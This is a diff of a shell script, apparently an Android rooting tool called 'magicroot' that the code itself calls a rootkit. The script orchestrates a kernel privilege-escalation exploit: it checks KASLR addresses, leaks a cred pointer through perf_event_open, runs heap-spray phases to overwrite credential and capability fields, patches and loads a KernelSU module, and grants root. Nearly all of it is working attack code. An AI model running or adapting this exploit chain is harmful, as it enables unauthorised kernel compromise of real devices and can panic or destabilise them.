 # an exact match, so a wrong profile/KASLR binary/cache can never slip through.
-EXPECT_PREPARE=$("$ADDRCALC" add "$PROFILE_KASLR_PREPARE_LINK" "$SLIDE" 2>/dev/null | tr -d '\r\n')
+EXPECT_PREPARE=$("$D/addrcalc" add "$PROFILE_KASLR_PREPARE_LINK" "$SLIDE" 2>/dev/null | tr -d '\r\n')
 if [ -z "$EXPECT_PREPARE" ] || [ "$PREPARE" != "$EXPECT_PREPARE" ]; then
     echo "FAIL=kaslr_crosscheck_prepare expect=${EXPECT_PREPARE:-none} got=$PREPARE link=$PROFILE_KASLR_PREPARE_LINK"
     exit 2
 fi
-SELINUX_BASE=$("$ADDRCALC" add "$PROFILE_KASLR_SELINUX_LINK" "$SLIDE" 2>/dev/null | tr -d '\r\n')
-EXPECT_SELINUX=$("$ADDRCALC" add "$SELINUX_BASE" 0xfffffffffffffff9 2>/dev/null | tr -d '\r\n')
+SELINUX_BASE=$("$D/addrcalc" add "$PROFILE_KASLR_SELINUX_LINK" "$SLIDE" 2>/dev/null | tr -d '\r\n')
+EXPECT_SELINUX=$("$D/addrcalc" add "$SELINUX_BASE" 0xfffffffffffffff9 2>/dev/null | tr -d '\r\n')
 if [ -z "$EXPECT_SELINUX" ] || [ "$SELINUX_ARG" != "$EXPECT_SELINUX" ]; then
     echo "FAIL=kaslr_crosscheck_selinux expect=${EXPECT_SELINUX:-none} got=$SELINUX_ARG link=$PROFILE_KASLR_SELINUX_LINK"
     exit 2
@@ -1556,7 +820,7 @@ patch_ko() {
     KO_CACHE_DIR=${KO_CACHE_DIR:-/data/local/tmp/.magic-ko-cache}
     KO_TEMPLATE_SHA=$(file_sha256 "$KO_TEMPLATE")
     KO_SYMS_SHA=$(file_sha256 "$SYMS")
-    KO_PATCH_SHA=$(file_sha256 "$KOPATCH_BIN")
+    KO_PATCH_SHA=$(file_sha256 "$D/ko_patch")
     KO_KEY=""
     if [ -n "$BOOT_ID" ]; then
         # Flavor + profile + template/syms content hashes are all identity
@@ -1593,7 +857,7 @@ patch_ko() {
     fi
     if [ "$KO_CACHE_HIT" != "1" ]; then
         rm -f "$D/ko_patch.self" 2>/dev/null || true
-        "$KOPATCH_BIN" "$KO_TEMPLATE" "$D/ksu-patched.ko" "$SYMS" "$SLIDE" "$(uname -r)" > "$D/ko_patch.log" 2>&1
+        "$D/ko_patch" "$KO_TEMPLATE" "$D/ksu-patched.ko" "$SYMS" "$SLIDE" "$(uname -r)" > "$D/ko_patch.log" 2>&1
         KO_PATCH_RC=$?
         cat "$D/ko_patch.log" 2>/dev/null
         if [ "$KO_PATCH_RC" != "0" ]; then
@@ -1673,7 +937,6 @@ echo "PERMISSIVE_CLEANUP=done"
 echo "== 3. SELinux permissive =="
 echo "boot_id=$BOOT_ID time=$(date '+%Y-%m-%d %H:%M:%S' 2>/dev/null) uptime=$(cut -d. -f1 /proc/uptime 2>/dev/null)" > "$MARK/PERMISSIVE_STARTED"
 mark PERMISSIVE_PRE
-shot_meta permissive
 if [ "$(getenforce)" != "Permissive" ]; then
     # 32 victims, matching phase1/phase2. The binaries were rebuilt with
     # MAXVICTIM=32; the old 24 clamp no longer applies.
@@ -1714,7 +977,7 @@ fi
 if [ "$MODULE_ALREADY_LIVE_ENFORCING" = "1" ]; then
     echo "== 3b. reuse live module after permissive =="
     : > "$D/ksu_grant.log"
-    if "$KSU_GRANT" > "$D/ksu_grant.log" 2>&1; then
+    if "$D/ksu_grant" > "$D/ksu_grant.log" 2>&1; then
         cat "$D/ksu_grant.log"
         KSU_GRANT_FD=$(sed -n 's/.*fd=\([-0-9][0-9]*\).*/\1/p' "$D/ksu_grant.log" | tail -1)
         echo "KSU_GRANT_METHOD=reboot_syscall_reuse_after_permissive fd=${KSU_GRANT_FD:-?}"
@@ -1736,22 +999,15 @@ CRED_BIT16=""
 CRED_PID=""
 SYNC="$MARK/sync.futex"
 CRED_TRY=0
-# rootkit v1.0.17: same-boot retries share a polluted heap and raise panic
-# risk. Default to one retry; three-plus attempts should be a fresh boot.
-CRED_TRY_MAX=${MAGICROOT_CRED_TRIES:-2}
-case "$CRED_TRY_MAX" in ''|*[!0-9]*) CRED_TRY_MAX=2 ;; esac
-[ "$CRED_TRY_MAX" -ge 1 ] 2>/dev/null || CRED_TRY_MAX=1
-[ "$CRED_TRY_MAX" -le 4 ] 2>/dev/null || CRED_TRY_MAX=2
-echo "CRED_RETRY_LIMIT=$CRED_TRY_MAX"
-# bit16=0 means cap_effective=cred+0x40 lacks CAP_SYS_MODULE. A fresh
-# cred_target is created only within the bounded same-boot retry budget.
-while [ "$CRED_TRY" -lt "$CRED_TRY_MAX" ]; do
+# bit16=0 means cap_effective=cred+0x40 lacks CAP_SYS_MODULE. Retry with a
+# fresh cred_target process before spending phase1/phase2.
+while [ "$CRED_TRY" -lt 4 ]; do
     CRED_TRY=$((CRED_TRY + 1))
     rm -f "$MARK/PHASE2_DONE" "$MARK/CAPBND_OK" "$MARK/FINTI_TRY" "$MARK/FINTI_RC" "$MARK/FINTI_SKIP" "$D/cred.log" "$SYNC"
-    MAGICROOT_ALLOW_SHELL="$LOAD_ALLOW_SHELL" "$CRED_TARGET" "$PREPARE" "$TP" "$MARK/PHASE2_DONE" "$D/ksu-patched.ko" > "$D/cred.log" 2>&1 &
+    MAGICROOT_ALLOW_SHELL="$LOAD_ALLOW_SHELL" "$D/cred_target" "$PREPARE" "$TP" "$MARK/PHASE2_DONE" "$D/ksu-patched.ko" > "$D/cred.log" 2>&1 &
     CRED_PID=$!
     # Single futex wait; no inotify fallback and no per-round shell parsing.
-    CRED_LINE=$("$WAIT_HELPER" futex-cred "$SYNC" 45000 "$CRED_PID" 2>/dev/null || true)
+    CRED_LINE=$("$D/wait_helper" futex-cred "$SYNC" 45000 "$CRED_PID" 2>/dev/null || true)
     CRED=""
     CRED_BIT16=""
     if [ -n "$CRED_LINE" ]; then
@@ -1776,7 +1032,6 @@ if [ -z "$CRED" ]; then
     grep -m1 '^ERR=perf_event_open' "$D/cred.log" 2>/dev/null || true
     grep -m1 '^ERR=mmap' "$D/cred.log" 2>/dev/null || true
     echo "HINT=perf leak (kmem_cache_alloc tracepoint) failed; check tracefs/perf_event_paranoid and SELinux state"
-    echo "HINT_CRED=do not keep retrying on the same boot; full reboot and rerun (rootkit v1.0.17)"
     exit 5
 fi
 LEAK_LINE=$(grep -m1 '^CRED=0x' "$D/cred.log" 2>/dev/null)
@@ -1794,8 +1049,7 @@ echo "== 5. fsuid/fsgid =="
 if [ "$SKIP_FSUID" = "1" ]; then
     echo "SKIP_FSUID=1"
 else
-    FSUID=$("$ADDRCALC" add "$CRED" 0x20)
-    shot_meta fsuid
+    FSUID=$("$D/addrcalc" add "$CRED" 0x20)
     run_v36 0 "$FSUID" "$ATTEMPTS_FSUID" 400 "$VICTIMS_FSUID" "$FRAG_PERMISSIVE" "$DRAIN_PERMISSIVE" "$MIN_PERMISSIVE"
     echo "fsuid step done (CapBnd 由 helper 在 phase1 后写入 CAPBND_OK)"
 fi
@@ -1810,7 +1064,6 @@ fi
 
 echo "== 6. phase1+phase2 =="
 # Victim count is shared by phase1/phase2; attempts/frag/drain depend on preset.
-    shot_meta phase1
     run_cred "$CRED" "$ATTEMPTS_CRED1" "$ATTEMPTS_CRED2" 400 \
     "$VICTIMS_CRED" "$FRAG_CRED" \
     "$DRAIN_CRED1" "$MIN_CRED1" \
@@ -1826,7 +1079,7 @@ MOD_WAIT_MS=${MAGICROOT_MODULE_WAIT_MS:-60000}
 case "$MOD_WAIT_MS" in ''|*[!0-9]*) MOD_WAIT_MS=60000 ;; esac
 [ "$MOD_WAIT_MS" -ge 5000 ] 2>/dev/null && [ "$MOD_WAIT_MS" -le 180000 ] 2>/dev/null || MOD_WAIT_MS=60000
 echo "MODULE_WAIT_LIMIT_MS=$MOD_WAIT_MS"
-MOD_LINE=$("$WAIT_HELPER" futex-live "$SYNC" "$MOD_WAIT_MS" 8000 "$TARGET_PID" 2>/dev/null || true)
+MOD_LINE=$("$D/wait_helper" futex-live "$SYNC" "$MOD_WAIT_MS" 8000 "$TARGET_PID" 2>/dev/null || true)
 case "$MOD_LINE" in
     LIVE) echo "MODULE_LOADED flavor=$KSU_FLAVOR" ;;
     SKIP) echo "FAIL=module_skip flavor=$KSU_FLAVOR"; exit 7 ;;
@@ -1891,7 +1144,7 @@ MAGICROOT_KSU_FLAVOR="$KSU_FLAVOR" MAGICROOT_KSU_MANAGER="$KSU_MANAGER_PKG" \
     MAGICROOT_ALLOW_SHELL_UI="$ALLOW_SHELL" MAGICROOT_ALLOW_SHELL_LOADED="$LOAD_ALLOW_SHELL" \
     MAGICROOT_BOOTSTRAP_SHELL="$BOOTSTRAP_SHELL" \
     MAGICROOT_ADB_ROOT="$ADB_ROOT" MAGICROOT_SU_ENTRY="$SU_ENTRY" \
-    "$KSU_GRANT" > "$D/ksu_grant.log" 2>&1
+    "$D/ksu_grant" > "$D/ksu_grant.log" 2>&1
 GRANT_RC=$?
 cat "$D/ksu_grant.log" 2>/dev/null
 KSU_GRANT_FD=$(sed -n 's/.*fd=\([-0-9][0-9]*\).*/\1/p' "$D/ksu_grant.log" | tail -1)
@@ -1909,7 +1162,7 @@ while [ "$GRANT_RC" != "0" ] && [ "$GRANT_TRY" -lt 3 ]; do
         MAGICROOT_EXPECT_KVER="$EXPECT_KVER" MAGICROOT_EXPECT_UAPI="$EXPECT_UAPI" \
         MAGICROOT_ALLOW_SHELL_UI="$ALLOW_SHELL" MAGICROOT_ALLOW_SHELL_LOADED="$LOAD_ALLOW_SHELL" \
         MAGICROOT_ADB_ROOT="$ADB_ROOT" MAGICROOT_SU_ENTRY="$SU_ENTRY" \
-        "$KSU_GRANT" > "$D/ksu_grant.log" 2>&1
+        "$D/ksu_grant" > "$D/ksu_grant.log" 2>&1
     GRANT_RC=$?
     cat "$D/ksu_grant.log" 2>/dev/null
     KSU_GRANT_FD=$(sed -n 's/.*fd=\([-0-9][0-9]*\).*/\1/p' "$D/ksu_grant.log" | tail -1)
@@ -1948,10 +1201,10 @@ if [ -n "${MAGICROOT_CUSTOM_KO:-}" ]; then
             echo "CUSTOM_KO=failed reason=not_aarch64 arch=$EM"
         elif [ -n "$VM" ] && ! printf '%s' "$VM" | grep -q '6\.12'; then
             echo "CUSTOM_KO=failed reason=vermagic_mismatch expected=6.12 actual=$VM"
-        elif [ -z "${SLIDE:-}" ] || [ -z "${SYMS:-}" ] || [ ! -f "$SYMS" ] || [ ! -x "$KOPATCH_BIN" ]; then
+        elif [ -z "${SLIDE:-}" ] || [ -z "${SYMS:-}" ] || [ ! -f "$SYMS" ] || [ ! -x "$D/ko_patch" ]; then
             echo "CUSTOM_KO=failed reason=patch_inputs_missing slide=${SLIDE:-} syms=${SYMS:-}"
         else
-            "$KOPATCH_BIN" "$CUSTOM_KO" "$CUSTOM_PATCHED" "$SYMS" "$SLIDE" "$TARGET_KERNEL" >> "$CUSTOM_LOG" 2>&1
+            "$D/ko_patch" "$CUSTOM_KO" "$CUSTOM_PATCHED" "$SYMS" "$SLIDE" "$TARGET_KERNEL" >> "$CUSTOM_LOG" 2>&1
             PATCH_RC=$?
             PATCH_LINE=$(grep -m1 '^PATCHED=' "$CUSTOM_LOG" 2>/dev/null)
             CUSTOM_MISSING=$(printf '%s\n' "$PATCH_LINE" | sed -n 's/^PATCHED=[0-9]* MISSING=\([0-9][0-9]*\).*/\1/p')
@@ -1981,44 +1234,7 @@ if [ -n "${MAGICROOT_CUSTOM_KO:-}" ]; then
     fi
 fi
 
-# Upstream-style KSU userspace setup after root grant (best effort).  The
-# 64560 reference installs ksud and relaunches the manager; on this port the
-# userspace su may be absent, so never make it fatal.
-if [ -x "${KSUD:-/nonexistent}" ]; then
-    KSU_INSTALL_LOG=$D/ksud-install.log
-    : > "$KSU_INSTALL_LOG" 2>/dev/null || true
-    if command -v su >/dev/null 2>&1; then
-        timeout ${MAGICROOT_KSUD_INSTALL_TIMEOUT:-120} su -c "$KSUD install" >> "$KSU_INSTALL_LOG" 2>&1
-        KSU_INSTALL_RC=$?
-    else
-        KSU_INSTALL_RC=skip_no_su
-    fi
-    echo "KSUD_INSTALL_RC=$KSU_INSTALL_RC"
-    if [ "$KSU_INSTALL_RC" = "0" ]; then
-        am force-stop "$KSU_MANAGER_PKG" >/dev/null 2>&1 || true
-        monkey -p "$KSU_MANAGER_PKG" -c android.intent.category.LAUNCHER 1 >/dev/null 2>&1 || true
-        echo "KSU_MANAGER_REFRESHED=1 package=$KSU_MANAGER_PKG"
-    fi
-fi
-
 grep -i kernelsu /proc/modules 2>/dev/null
-susfs_load
-if [ "${MAGICROOT_STP_COMPAT:-0}" = "1" ]; then
-    rm -f "$D/su" 2>/dev/null || true
-    if grep -q " $D/product_bin /product/bin " /proc/mounts 2>/dev/null; then
-        umount /product/bin 2>/dev/null || true
-    fi
-    rm -rf "$D/product_bin" 2>/dev/null || true
-    echo "SU_SURFACE_CLEAN=ok reason=stp_compat"
-fi
-if [ -e /system/bin/su ] || [ -L /system/bin/su ]; then
-    echo "SYSTEM_SU=present"
-else
-    echo "SYSTEM_SU=absent"
-fi
-if [ "${MAGICROOT_STP_COMPAT:-0}" = "1" ]; then
-    stp_clear_fix
-fi
 cleanup_stale_98260_rootd
 echo "DONE"
 
@@ -2029,7 +1245,6 @@ if [ "$AB_EXPORT" = "1" ]; then
 fi
 
 exit 0
-
 
 
 
